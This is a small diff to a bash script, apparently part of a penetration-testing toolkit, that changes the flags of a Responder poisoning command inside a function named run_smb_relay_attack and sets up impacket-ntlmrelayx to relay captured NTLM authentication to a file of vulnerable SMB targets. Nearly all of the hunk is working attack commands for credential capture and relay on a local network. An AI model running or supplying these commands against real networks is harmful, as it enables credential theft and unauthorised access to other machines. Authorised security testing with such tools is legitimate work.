@@ -333,7 +333,7 @@ run_smb_relay_attack() {
 
     echo -e "${CYAN}Starting Responder on interface $network_interface...${RESET}"
     tmux send-keys -t "$RESPONDER_PANE" \
-        "responder -I $network_interface -rwdPv 2>&1 | tee -a responder_$(date +%s).log" C-m || return 1
+        "responder -I $network_interface -dwv 2>&1 | tee -a responder_$(date +%s).log" C-m || return 1
 
     # The pane starts in RUN_DIR, so use the fixed filename without shell interpolation.
     relay_command="impacket-ntlmrelayx -smb2support -tf vulnerable_smb_targets.txt"
